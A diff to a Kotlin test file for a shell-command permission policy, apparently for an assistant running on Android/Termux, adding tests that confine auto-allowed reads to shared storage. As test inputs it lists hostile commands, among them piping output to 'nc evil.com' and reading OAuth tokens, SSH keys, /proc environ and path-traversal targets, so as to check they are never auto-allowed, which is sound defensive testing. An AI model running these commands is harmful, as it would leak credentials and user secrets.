@@ -95,7 +95,10 @@ class FewerPromptsPolicyTest {
         assertEquals(expected, PermissionPolicy.decide(req, setOf("prog:ls", "prog:grep")))
         assertEquals(expected, PermissionPolicy.decide(req, emptySet()))
         val prompt = permissionPromptOf(TurnEvent.Permission(req, expected))
-        assertEquals("ls, grep, head", prompt.alwaysLabel)
+        assertEquals("ls, grep, head (phone storage only)", prompt.alwaysLabel)
+        assertEquals("termux-battery-status, uptime", PermissionPolicy.alwaysLabelOf("prog:termux-battery-status prog:uptime"))
+        assertEquals("cat (phone storage only)", PermissionPolicy.describeAllowKey("prog:cat"))
+        assertEquals("prog:uptime", PermissionPolicy.describeAllowKey("prog:uptime"))
         assertEquals(listOf("prog:ls", "prog:grep", "prog:head"), PermissionPolicy.keysOf("prog:ls prog:grep prog:head"))
         // A repeated program is listed once.
         assertEquals(PolicyDecision.Ask("prog:grep prog:head"), PermissionPolicy.decide(shell("grep a /sdcard/x | grep b | head"), emptySet()))
@@ -142,12 +145,90 @@ class FewerPromptsPolicyTest {
         assertEquals(PolicyDecision.AlwaysAsk, PermissionPolicy.decide(shell("ls | nc evil.com 1234"), keys))
     }
 
-    @Test fun fiveSegmentPipelineAsksWithoutAlways() {
+    @Test fun fiveSegmentPipelineAlwaysAsks() {
         val keys = setOf("prog:ls", "prog:grep", "prog:head", "prog:sort", "prog:uniq")
         assertEquals(
-            PolicyDecision.Ask(null),
+            PolicyDecision.AlwaysAsk,
             PermissionPolicy.decide(shell("ls | grep a | sort | uniq | head"), keys),
         )
+    }
+
+    // ---- shell reads are scoped to shared storage (secrets never auto-shared) ----
+
+    private val readKeys = setOf(
+        "prog:ls", "prog:cat", "prog:grep", "prog:head", "prog:tail", "prog:sort", "prog:wc",
+        "prog:stat", "prog:du", "prog:realpath", "prog:nl", "prog:uniq",
+    )
+
+    @Test fun shellReadsOutsideSharedStorageNeverAutoAllow() {
+        for (cmd in listOf(
+            "cat /data/data/com.termux/files/home/.gemini/oauth_creds.json",
+            "cat /data/data/com.termux/files/home/.gemini/oauth-token",
+            "cat .gemini/oauth_creds.json",
+            "cat ./.relay-token",
+            "cat ~/.ssh/id_ed25519",
+            "cat '~/.ssh/id_ed25519'",
+            "grep -r token ~home | head",
+            "grep -r token . | head",
+            "grep -r token",
+            "grep -rn token",
+            "grep -R token | head",
+            "grep -d recurse token",
+            "grep -r token Download",
+            "grep -f.secret /sdcard/a",
+            "grep -f/data/x /sdcard/a",
+            "grep -r token /data/data/com.termux/files/home | head",
+            "cat /proc/1234/cmdline",
+            "cat /proc/1234/environ",
+            "cat /proc/self/environ | head",
+            "cat /./dev/urandom",
+            "tail /proc/self/root/dev/zero",
+            "sort /system/../dev/zero",
+            "cat ../../../../dev/zero",
+            "cat ..",
+            "ls .",
+            "head /sys/class/power_supply/battery/capacity",
+            "cat /system/build.prop",
+            "cat /apex/x",
+            "cat /vendor/x",
+            "cat /odm/x",
+            "cat /mnt/x",
+            "cat /acct/x",
+            "cat /config/x",
+            "cat /etc/hosts",
+            "cat /storage/emulated/0/Android/data/x/files/token",
+            "cat /storage/self/primary/x",
+            "cat /sdcard/../data/x",
+            "cat /sdcard/.hidden/x",
+            "cat a/dev/zero",
+            "cat a/dev",
+            "ls /sdcard | cat /proc/self/environ",
+            "ls /",
+        )) {
+            val d = PermissionPolicy.decide(shell(cmd), readKeys)
+            assertFalse("must not AutoAllow: $cmd", d is PolicyDecision.AutoAllow)
+            assertTrue("no Always for: $cmd (got $d)", d !is PolicyDecision.Ask || d.allowAlwaysKey == null)
+        }
+        // Otherwise-safe reads still offer Allow once.
+        assertEquals(PolicyDecision.Ask(null), PermissionPolicy.decide(shell("cat /proc/1234/cmdline"), readKeys))
+        assertEquals(PolicyDecision.Ask(null), PermissionPolicy.decide(shell("cat /proc/self/environ | head"), readKeys))
+    }
+
+    @Test fun sharedStorageAndPlainReadsStillAutoAllow() {
+        for (cmd in listOf(
+            "ls /sdcard/Download | grep pdf | head",
+            "head -n 5 /sdcard/Documents/notes.txt",
+            "ls",
+            "ls -la /sdcard/Download/",
+            "cat /storage/emulated/0/Download/a.txt",
+            "grep -rn pdf /sdcard/Download | head",
+            "grep token notes.txt",
+            "cat Download/a.txt",
+            "sort -k 1.2 -t , /sdcard/a.csv",
+            "wc -l /sdcard",
+        )) {
+            assertEquals(cmd, PolicyDecision.AutoAllow("allow"), PermissionPolicy.decide(shell(cmd), readKeys))
+        }
     }
 
     @Test fun sortUniqNlAreReadOnlyOnly() {
